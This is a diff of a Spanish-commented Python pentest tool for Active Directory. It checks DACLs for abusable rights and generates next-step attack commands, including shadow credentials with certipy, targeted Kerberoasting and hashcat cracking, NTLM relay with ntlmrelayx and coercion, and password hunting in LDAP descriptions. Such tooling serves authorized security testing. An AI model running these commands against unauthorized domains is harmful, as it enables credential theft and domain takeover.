-              note=f"¿esta credencial tiene control abusable (GenericAll/WriteDACL/WriteOwner/…) sobre '{grp}'? → escalada directa a Domain Admin")
+        rights = _parse_daclread_rights(out, _ACL_GROUP_ATTRS)
+        _dstep([f"TARGET={grp}", f"PRINCIPAL={u}"], bool(rights), out,
+               note=f"¿esta credencial tiene control abusable (GenericAll/WriteDACL/WriteOwner/…) sobre '{grp}'? → escalada directa a Domain Admin")
         # 2b) pasada específica para WriteMembers aislado (right GUID-específico sobre el atributo 'member'):
         rc_wm, out_wm = _dacl([f"TARGET={grp}", f"PRINCIPAL={u}", "RIGHTS=WriteMembers", "ACTION=read"])
-        _step(res, f"{nxc} ldap {ip} {shown_auth} -M daclread -o TARGET={shlex.quote(grp)} PRINCIPAL={u} RIGHTS=WriteMembers",
-              _daclread_has_ace(out_wm), _m(out_wm),
+        _dstep([f"TARGET={grp}", f"PRINCIPAL={u}", "RIGHTS=WriteMembers"],
+              _daclread_has_ace(out_wm), out_wm,
               note=f"¿la credencial tiene WriteMembers (right GUID-específico) sobre '{grp}'? → añadir miembros directamente")
         if _daclread_has_ace(out_wm) and "WriteMembers" not in rights:
             rights = rights + ["WriteMembers"]   # bandera para _acl_abuse_cmds (add groupMember directo, 1 paso)
-        _grp_txt = (f"AD (cred {u}): «{u}» tiene {', '.join(rights)} sobre '{grp}' → escalada DIRECTA a {grp} "
-                    "(meterse en el grupo) — la ruta que normalmente hay que buscar con BloodHound a mano")
-        if rights and _add_once(res, "critica", _grp_txt, f"ACL {grp}", seen):
+        _grp_txt = (f"AD (cred {u}): «{u}» tiene {', '.join(rights)} sobre '{grp}'{_via(out + out_wm)} → escalada "
+                    f"DIRECTA a {grp} (meterse en el grupo) — la ruta que normalmente hay que buscar con BloodHound a mano")
+        _grp_sev = "critica"
+        if rights == ["AllExtendedRights"]:   # las fuentes públicas no coinciden en si deja añadir miembros
+            _grp_sev = "alta"
+            _grp_txt = (f"AD (cred {u}): «{u}» tiene AllExtendedRights sobre '{grp}'{_via(out)} → a verificar: puede "
+                        "que permita añadir miembros al grupo")
+        if rights and not admin_in and _add_once(res, _grp_sev, _grp_txt, f"ACL {grp}", seen):
             _attach_cmd(res, _grp_txt, _acl_abuse_cmds(rights, grp, u, secret, is_hash, domain, ip))
     # 2c) WriteDacl heredado → auto-concesión de DCSync (técnica de 2 saltos, ver
     # _acl_chain_cmds): un grupo intermedio NO HV (p. ej. 'Exchange Windows Permissions', ver
@@ -20222,17 +20459,15 @@ def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_a
     if not dcsync_viable:
         for grp in _ACL_WRITEDACL_GROUPS:
             rc, out = _dacl([f"TARGET={grp}", f"PRINCIPAL={u}", "ACTION=read"])
-            rights = _parse_daclread_rights(out)
-            _step(res, f"{nxc} ldap {ip} {shown_auth} -M daclread -o TARGET={shlex.quote(grp)} PRINCIPAL={u}",
-                  bool(rights), _m(out),
+            rights = _parse_daclread_rights(out, _ACL_GROUP_ATTRS)
+            _dstep([f"TARGET={grp}", f"PRINCIPAL={u}"], bool(rights), out,
                   note=f"¿esta credencial tiene control abusable sobre el grupo intermedio '{grp}'? (no es Domain Admins, "
                        "pero puede tener WriteDacl sobre el dominio — ver el siguiente check)")
             if not rights:
                 continue
             rc_g, out_g = _dacl([f"TARGET_DN={base_dn}", f"PRINCIPAL={grp}", "ACTION=read"])
             grp_dom_rights = _parse_daclread_rights(out_g)
-            _step(res, f"{nxc} ldap {ip} {shown_auth} -M daclread -o TARGET_DN={base_dn} PRINCIPAL={shlex.quote(grp)}",
-                  bool(grp_dom_rights), _m(out_g),
+            _dstep([f"TARGET_DN={base_dn}", f"PRINCIPAL={shlex.quote(grp)}"], bool(grp_dom_rights), out_g,
                   note=f"¿'{grp}' tiene a su vez control abusable (WriteDACL/GenericAll/WriteOwner) sobre el dominio raíz? → "
                        f"si sí, unirte a '{grp}' te da esa ruta a DCSync en 2 saltos")
             if any(r in grp_dom_rights for r in ("GenericAll", "FullControl", "WriteDACL", "WriteOwner", "AllExtendedRights")):
@@ -20248,55 +20483,35 @@ def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_a
     # GenericAll — antes se perdía.
     for acc in _ACL_HV_ACCOUNTS:
         rc, out = _dacl([f"TARGET={acc}", f"PRINCIPAL={u}", "ACTION=read"])
-        rights = _parse_daclread_rights(out)
-        _step(res, f"{nxc} ldap {ip} {shown_auth} -M daclread -o TARGET={shlex.quote(acc)} PRINCIPAL={u}",
-              bool(rights), _m(out),
-              note=f"¿esta credencial tiene control abusable (GenericAll/WriteDACL/WriteOwner/…) sobre la CUENTA "
-                   f"'{acc}'? → resetarle la contraseña y entrar directamente como ella, sin pasar por ningún grupo")
+        rights = _parse_daclread_rights(out, _ACL_ACCOUNT_ATTRS)
+        _dstep([f"TARGET={acc}", f"PRINCIPAL={u}"], bool(rights), out,
+               note=f"¿esta credencial tiene control abusable (GenericAll/WriteDACL/WriteOwner/…) sobre la CUENTA "
+                    f"'{acc}'? → tomar su control y entrar como ella, sin pasar por ningún grupo")
         rc_rp, out_rp = _dacl([f"TARGET={acc}", f"PRINCIPAL={u}", "RIGHTS=ResetPassword", "ACTION=read"])
-        _step(res, f"{nxc} ldap {ip} {shown_auth} -M daclread -o TARGET={shlex.quote(acc)} PRINCIPAL={u} RIGHTS=ResetPassword",
-              _daclread_has_ace(out_rp), _m(out_rp),
+        _dstep([f"TARGET={acc}", f"PRINCIPAL={u}", "RIGHTS=ResetPassword"],
+              _daclread_has_ace(out_rp), out_rp,
               note=f"¿la credencial tiene ResetPassword (right GUID-específico) sobre '{acc}'? → reset directo")
         if _daclread_has_ace(out_rp) and "ResetPassword" not in rights:
             rights = rights + ["ResetPassword"]   # bandera para _acl_abuse_cmds (set password directo)
-        _acc_txt = (f"AD (cred {u}): «{u}» tiene {', '.join(rights)} sobre la cuenta '{acc}' → resetear su "
-                    "contraseña DIRECTAMENTE y entrar como ella (no hace falta meterse en ningún grupo)")
-        if rights and _add_once(res, "critica", _acc_txt, f"ACL cuenta {acc}", seen):
-            _attach_cmd(res, _acc_txt, _acl_abuse_cmds(rights, acc, u, secret, is_hash, domain, ip, kind="account"))
-            # Alternativa a 'set password': Shadow Credentials (msDS-KeyCredentialLink) con certipy
-            # — el camino REAL en varios writeups de AD recientes (Certified/Logging/TombWatcher…,
-            # operador: técnica más citada en writeups de ACL abuse) cuando la cuenta de alto valor
-            # es una gMSA/cuenta de EQUIPO (su contraseña la gestiona el KDS root key del DC, NO se
-            # puede poner por LDAP) o exige 'Smart card is required' (rompe el login por contraseña
-            # pero NO el PKINIT por certificado) — en ambos casos GenericWrite/GenericAll SÍ permite
-            # añadir una credencial de certificado propia y sacar el hash NT autenticándose con ella.
-            if domain and any(r in rights for r in ("GenericAll", "FullControl", "GenericWrite", "WriteProperties", "Self")):
-                _shadow_shown = ("-hashes " + _sec_disp(secret, True)) if is_hash else ("-p " + _sec_disp(secret))
-                res["next"].append(
-                    f"certipy shadow auto -u {shlex.quote(u + '@' + domain)} {_shadow_shown} -account {shlex.quote(acc)} "
-                    f"-dc-ip {ip}   # alternativa a 'set password': Shadow Credentials — necesaria si '{acc}' es "
-                    "una gMSA/cuenta de equipo o exige smart card (ahí un reset de contraseña normal no vale)")
-                # Alternativa SIGILOSA a 'set password' (que es RUIDOSO: rompe el login del dueño y deja
-                # rastro): Kerberoast DIRIGIDO. Con GenericWrite/GenericAll sobre la cuenta le plantas un
-                # SPN cualquiera, pides su TGS y lo crackeas offline — NO le tocas la contraseña, así que
-                # el dueño no se entera. 4 pasos, el último es LIMPIEZA (quitar el SPN). SOLO LECTURA por
-                # parte de palantir: es next-step manual, el operador decide (como Shadow Creds / set pwd).
-                _tk_cred = f"-u {shlex.quote(u)} -p " + _sec_disp(secret, is_hash)   # bloodyAD: hash → -p :hash
-                _tk_base = f"bloodyAD --host {ip} -d {domain} {_tk_cred}"
-                _tk_spn = f"HTTP/kerb.{domain}"
-                _tk_gus = _impacket_suggest_bin("GetUserSPNs")
-                _tk_auth = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}" + (" -hashes " + _sec_disp(secret, True) if is_hash else "")
-                res["next"].append(
-                    f"{_tk_base} set object {shlex.quote(acc)} servicePrincipalName -v {shlex.quote(_tk_spn)}   "
-                    f"# Kerberoast dirigido (SIGILOSO, alternativa a 'set password'): 1) le plantas un SPN a '{acc}'")
-                res["next"].append(
-                    f"{_tk_gus} {_tk_auth} -request-user {shlex.quote(acc)} -dc-ip {ip} -outputfile tgs_{acc}.hash   "
-                    f"# 2) pides SOLO el TGS de '{acc}' (no de todo el dominio) → hash crackeable")
-                res["next"].append(
-                    f"hashcat -m 13100 tgs_{acc}.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline (TGS RC4 = 13100; si el hash es $krb5tgs$18$/$17$ = AES, usa -m 19700/19600)")
-                res["next"].append(
-                    f"{_tk_base} set object {shlex.quote(acc)} servicePrincipalName   "
-                    f"# 4) LIMPIEZA: borra el SPN que plantaste (sin -v lo quita) — deja la cuenta como estaba")
+        if not rights or admin_in:
+            continue
+        attrs = _daclread_write_attrs(out)
+        can_reset = any(r in rights for r in _ACL_RESET_RIGHTS)
+        if can_reset:
+            _how = "resetear su contraseña DIRECTAMENTE y entrar como ella (no hace falta meterse en ningún grupo)"
+        elif "WriteDACL" in rights or "WriteOwner" in rights:
+            _how = "resetear su contraseña tras concederte GenericAll y entrar como ella"
+        else:
+            _how = "Shadow Credentials o Kerberoast dirigido (estos derechos no permiten resetear su contraseña)"
+        _acc_txt = f"AD (cred {u}): «{u}» tiene {', '.join(rights)} sobre la cuenta '{acc}'{_via(out + out_rp)} → {_how}"
+        if _add_once(res, "critica", _acc_txt, f"ACL cuenta {acc}", seen):
+            _attach_cmd(res, _acc_txt, _acl_abuse_cmds(rights, acc, u, secret, is_hash, domain, ip,
+                                                       kind="account", attrs=attrs))
+            # Con reset posible, las vías que no rompen el login del dueño van como alternativa.
+            if can_reset and any(r in rights for r in ("GenericAll", "FullControl")):
+                res["next"].extend(_acl_account_write_cmds(acc, u, secret, is_hash, domain, ip))
+            elif can_reset and any(r in rights for r in ("GenericWrite", "WriteProperties", "WriteProperty", "Self")):
+                res["next"].extend(_acl_account_write_cmds(acc, u, secret, is_hash, domain, ip, attrs))
     # Sin esto, 11 consultas fallidas se leían como 'no hay ACLs abusables'.
     if dacl_fail:
         _add_once(res, "info",
@@ -20304,6 +20519,17 @@ def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_a
                   f"«{_m(dacl_fail[-1])}»: esas DACL NO se comprobaron; que no salga ninguna ACL abusable no "
                   "significa que no la haya (revisa con BloodHound/bloodyAD)",
                   f"AD (cred {u}): daclread NO concluyente", seen)
+    if admin_in or (dacl_calls and len(dacl_fail) >= len(dacl_calls)):
+        return
+    # El alcance se dice una vez: que no salga nada no significa que no haya derechos en otros sitios.
+    _scope = ", ".join(("el dominio",) + _ACL_HV_GROUPS + _ACL_HV_ACCOUNTS + _ACL_WRITEDACL_GROUPS)
+    _txt = (f"AD (cred {u}): ACL revisadas solo sobre {_scope}"
+            + (" y solo permisos DIRECTOS (los heredados por grupos NO se comprobaron)" if sids is None else
+               " (permisos propios y por grupos)")
+            + "; los derechos sobre otras cuentas, grupos, equipos u OU no se miraron (bloodyAD get writable / BloodHound)")
+    if _add_once(res, "info", _txt, "ACL revisadas solo sobre" + (" (directos)" if sids is None else ""), seen):
+        _attach_cmd(res, _txt, [f"bloodyAD --host {ip} -d {domain} -u {shlex.quote(u)} -p {_sec_disp(secret, is_hash)} "
+                                "get writable   # todo lo que esta cuenta puede escribir (solo lectura)"])
 
 
 
@@ -20968,7 +21194,9 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 # o un login realmente fallido — ver _ld_mark).
                 _ld_mark(f"grupo '{grp}'", rc, out)
                 continue
-            _add_once(res, "alta",
+            # Solo el Administrator integrado en DA/EA es lo de fábrica: no es un hallazgo.
+            _stock = grp in ("Domain Admins", "Enterprise Admins") and [m.lower() for m in members] == ["administrator"]
+            _add_once(res, "info" if _stock else "alta",
                       f"AD (cred {u}): '{grp}' — {len(members)} miembro(s): "
                       + ", ".join(members[:15]) + (" …" if len(members) > 15 else ""),
                       f"miembros {grp}", seen)
@@ -21725,10 +21953,11 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     if desc_hit:
         _ldescc_f = (f"LDAP (cred {u}): la descripción de algún usuario podría contener una contraseña — "
             "revisa la salida cruda del paso 'get-desc-users'")
-        res["findings"].append(("alta", _ldescc_f))
-        _attach_cmd(res, _ldescc_f, [
-            f"{nxc} ldap {ip} {shown_auth} -M get-desc-users | grep -iE 'pass|pwd|cred|clave'"
-            "   # la contraseña suele estar LITERAL en el campo description; léela y pruébala en otros servicios"])
+        # Las descripciones son las mismas con cualquier credencial: un solo aviso.
+        if _add_once(res, "alta", _ldescc_f, "la descripción de algún usuario", seen):
+            _attach_cmd(res, _ldescc_f, [
+                f"{nxc} ldap {ip} {shown_auth} -M get-desc-users | grep -iE 'pass|pwd|cred|clave'"
+                "   # la contraseña suele estar LITERAL en el campo description; léela y pruébala en otros servicios"])
     # ── Lote LDAP (OSCP-safe, SOLO LECTURA): atributos filtrados + recon de AD ──
     # Batched igual que los lotes SMB. Módulos: dump-computers (FQDN+OS de TODOS los
     # equipos), get-info-users ('info' puede contener contraseñas), get-userPassword /
@@ -25449,7 +25678,8 @@ def quick_wins(footprints, vulns=None):
         wins.append({"sev": "critica",
                      "title": f"{v['product']} en puerto {v['ports'][0]}: {v['known_note']}",
                      "cmds": cmds, "targeted": True})   # searchsploit -x <edb> es específico del producto
-    wins.sort(key=lambda w: SEV_ORDER.get(w["sev"], 9))
+    # A igual severidad, un simple «credencial válida» va detrás de lo que aporta un secreto o una cuenta.
+    wins.sort(key=lambda w: (SEV_ORDER.get(w["sev"], 9), "credencial aportada válida" in w["title"]))
     # Dedup DESPUÉS de ordenar: un MISMO next-step se muestra una sola vez, en el win de MAYOR
     # severidad (p. ej. el bloodhound de la Fase 5d, común a varios hallazgos) — así la caja de
     # quick wins no repite el mismo comando 6-7 veces seguidas. Se compara el comando SIN su
@@ -29111,6 +29341,46 @@ def _fill_cred_placeholder(footprints):
         _fold_same_cred_steps(footprints, [(c[0], c[1]) for c in known] + now, top[0])
 
 
+_KRB_ONLY_USER_RE = re.compile(r"^(\w+): STATUS_NOT_SUPPORTED con NTLM, pero «([^»]+)» SÍ es")
+
+
+def _demote_redundant_krb(footprints):
+    """El aviso "solo entra por Kerberos" baja a info si el mismo protocolo ya trae esa credencial
+    como válida o admin: era una segunda «alta» sobre lo mismo. Muta `footprints`."""
+    for fpr in footprints:
+        texts = [str(t) for _s, t in fpr["findings"]]
+        for i, (sev, text) in enumerate(fpr["findings"]):
+            m = _KRB_ONLY_USER_RE.search(str(text))
+            if m and sev == "alta" and any(
+                    t.startswith(f"{m.group(1)}: credencial aportada") and f"«{m.group(2)}:" in t for t in texts):
+                fpr["findings"][i] = ("info", text)
+
+
+def _append_ad_path(footprints, ip, services, local_auth, base):
+    """Reasoner de caminos AD: del hallazgo al CAMINO. Sobre lo que YA se detectó (no re-escanea),
+    construye el grafo de ataque y añade a `footprints` la ruta más corta a Domain Admin desde el
+    foothold actual. Recommend-only. Si ya había uno (antes de --spray), lo sustituye."""
+    try:
+        footprints[:] = [f for f in footprints if f.get("proto") != "adpath"]
+        # El reasoner razona SOLO sobre los hallazgos de los footprints (AD y demás), NO sobre los
+        # añadidos de _all_findings: los resúmenes de searchsploit ("<prod> <ver>: N exploits en
+        # exploit-db … — verificar") y los destacados NSE ("NSE marca VULNERABLE: …") NO son abusos
+        # AD y sus textos podían chocar por azar con una regla amplia (un producto llamado p. ej.
+        # "GoodSync Server" disparaba un 'Camino a Domain Admin' CRÍTICO inventado). Todas las aristas
+        # AD reales nacen de footprints, así que restringir la entrada no pierde ninguna.
+        findings = [f for fp in footprints for f in fp["findings"]]
+        cmds = {t: c for fp in footprints for t, c in (fp.get("_cmd_for") or {}).items()}
+        # «Tienes credencial» = un login CONFIRMADO, no que se pasara -u (con --local-auth, solo
+        # LDAP prueba una cuenta de dominio).
+        fpr = _ad_path_footprint(findings, ip,
+                                 has_creds=_creds_confirmed(footprints, ("ldap",) if local_auth else _AD_CRED_PROTOS),
+                                 is_dc=is_domain_controller(services), finding_cmds=cmds)
+        if fpr:
+            footprints.append(fpr)
+    except Exception as e:
+        _phase_fail("reasoner de caminos AD", e, base)
+
+
 def _combine_relay_opportunity(footprints, ip):
     """Combina SMB signing no requerido (fp_smb, metadata interna '_signing_disabled') con un
     primitivo de coacción NTLM confirmado por MSRPC (fp_msrpc, '_coerce'/'_coerce_via') del
@@ -29121,9 +29391,9 @@ def _combine_relay_opportunity(footprints, ip):
     reutilizó de un findings.json anterior, _norm_fp conserva estas claves igual que conserva
     cualquier otra) — colocarlo aquí en vez de dentro de footprint_services() es justo lo que
     hace que funcione en los dos casos. Si los dos aparecen: coaccionar al equipo a
-    autenticarse contra un listener propio y reenviar esa misma autenticación de vuelta a SU
-    PROPIO SMB (ntlmrelayx) da una sesión como la cuenta de MÁQUINA del equipo — sin crackear
-    ni robar ninguna contraseña. Las claves '_signing_disabled'/'_coerce'/'_coerce_via' son
+    autenticarse contra un listener propio y reenviar esa autenticación a otro equipo sin firma
+    (ntlmrelayx) da sesión como su cuenta de MÁQUINA. Reenviarla a sí mismo está bloqueado desde
+    MS08-068 salvo CVE-2025-33073, que no se comprueba aquí: por eso es «media». Las claves '_signing_disabled'/'_coerce'/'_coerce_via' son
     metadata interna: se sacan SIEMPRE (haya combinación o no), ANTES del primer write_reports
     de este run, para que nunca lleguen a filtrarse al HTML/findings.json."""
     smb_fp = next((f for f in footprints if f.get("proto") == "smb"), None)
@@ -29133,17 +29403,15 @@ def _combine_relay_opportunity(footprints, ip):
     coerce_via = rpc_fp.pop("_coerce_via", "") if rpc_fp else ""
     if smb_fp and signing_disabled and coerce_ok:
         _relay_txt = (
-            f"SMB+MSRPC: relay REFLEXIVO viable — {coerce_via} expuesto (MSRPC) + SMB signing no "
-            "requerido (arriba): coacciona al equipo a autenticarse contra tu listener y reenvía esa "
-            "misma autenticación de vuelta a SU PROPIO SMB con ntlmrelayx → sesión autenticada como "
-            "la cuenta de MÁQUINA del equipo (a menudo admin local de sí misma)")
-        smb_fp["findings"].append(("critica", _relay_txt))
+            f"SMB+MSRPC: posible relay NTLM, SIN comprobar — {coerce_via} expuesto (MSRPC) + SMB signing no "
+            "requerido (arriba): la autenticación forzada de este equipo se puede reenviar a OTRO equipo "
+            "sin firma. Reenviarla a él mismo (reflexivo) solo vale si le falta el parche de CVE-2025-33073")
+        smb_fp["findings"].append(("media", _relay_txt))
         _attach_cmd(smb_fp, _relay_txt, [
-            f"ntlmrelayx.py -t smb://{ip} -smb2support   # EN PARALELO: coercer coerce -u USER -p PASS "
-            f"-d DOMINIO --target-ip {ip} --listener-ip TU_IP (o petitpotam.py -u USER -p PASS -d "
-            f"DOMINIO TU_IP {ip}) — relay REFLEXIVO ({coerce_via} + signing no requerido, ambos "
-            "confirmados arriba): la autenticación forzada del equipo se reenvía de vuelta a su "
-            "propio SMB → sesión como cuenta de MÁQUINA (de ahí, secretsdump.py vía esa sesión)"])
+            f"nxc smb {ip} -u USER -p PASS -M ntlm_reflection   # ¿vulnerable al relay reflexivo "
+            "(CVE-2025-33073)? Si no responde (registro remoto), queda sin comprobar",
+            f"ntlmrelayx.py -t smb://OTRO_EQUIPO_SIN_FIRMA -smb2support   # EN PARALELO: coercer coerce -u USER "
+            f"-p PASS -d DOMINIO --target-ip {ip} --listener-ip TU_IP ({coerce_via} confirmado arriba)"])
 
 
 # Proto de cada fp_* → cómo llama brutespray a ESE MISMO servicio (confirmado contra
@@ -30359,26 +30627,8 @@ def run_one(ip, name, args, folder=None):
     # ambos aparecen — ver _combine_relay_opportunity. ANTES del reasoner (su arista nace de este
     # hallazgo) y de los rellenos de placeholders (que así rellenan también su comando).
     _combine_relay_opportunity(footprints, ip)
-    # Reasoner de caminos AD (v2.12.0): del hallazgo al CAMINO. Sobre lo que YA se detectó (no
-    # re-escanea), construye el grafo de ataque y calcula la ruta más corta a Domain Admin desde el
-    # foothold actual. Recommend-only. Otro footprint meta; antes del ledger para que la ruta salga
-    # ANTES del "qué no se comprobó". Se deriva de _all_findings con los footprints ya recogidos.
-    try:
-        # El reasoner razona SOLO sobre los hallazgos de los footprints (AD y demás), NO sobre los
-        # añadidos de _all_findings: los resúmenes de searchsploit ("<prod> <ver>: N exploits en
-        # exploit-db … — verificar") y los destacados NSE ("NSE marca VULNERABLE: …") NO son abusos
-        # AD y sus textos podían chocar por azar con una regla amplia (un producto llamado p. ej.
-        # "GoodSync Server" disparaba un 'Camino a Domain Admin' CRÍTICO inventado). Todas las aristas
-        # AD reales nacen de footprints, así que restringir la entrada no pierde ninguna.
-        _ad_findings = [f for fp in footprints for f in fp["findings"]]
-        # «Tienes credencial» = un login CONFIRMADO, no que se pasara -u (con --local-auth, solo
-        # LDAP prueba una cuenta de dominio).
-        _adp_fp = _ad_path_footprint(_ad_findings, ip, has_creds=_creds_confirmed(
-            footprints, ("ldap",) if args.local_auth else _AD_CRED_PROTOS))
-        if _adp_fp:
-            footprints.append(_adp_fp)
-    except Exception as e:
-        _phase_fail("reasoner de caminos AD", e, base)
+    _demote_redundant_krb(footprints)
+    _append_ad_path(footprints, ip, services, args.local_auth, base)
     render_footprint(footprints)
 
     # Se guarda en findings.json (ver write_reports) para que un futuro --resume sepa qué
@@ -30514,6 +30764,15 @@ def run_one(ip, name, args, folder=None):
                         _add_creds_footprint(footprints, f)
                     _drop_partial_user_lists(footprints)
                     render_footprint(_spray_reuse)
+                    # El camino a DA y los «-u USER -p PASS» se hicieron sin lo que halló --spray.
+                    _demote_redundant_krb(footprints)
+                    _append_ad_path(footprints, ip, services, args.local_auth, base)
+                    if footprints[-1].get("proto") == "adpath":
+                        render_footprint(footprints[-1:])
+                    if domains:
+                        _fill_domain_placeholder(footprints, ad_domain_for_spray)
+                    _fill_netbios_placeholder(footprints, netbios_computer_name(services, host) or _nxc_name)
+                    _fill_cred_placeholder(footprints)
                 except Exception as e:
                     _phase_fail("password spraying (retroalimentación)", e, base)
         except Exception as e:
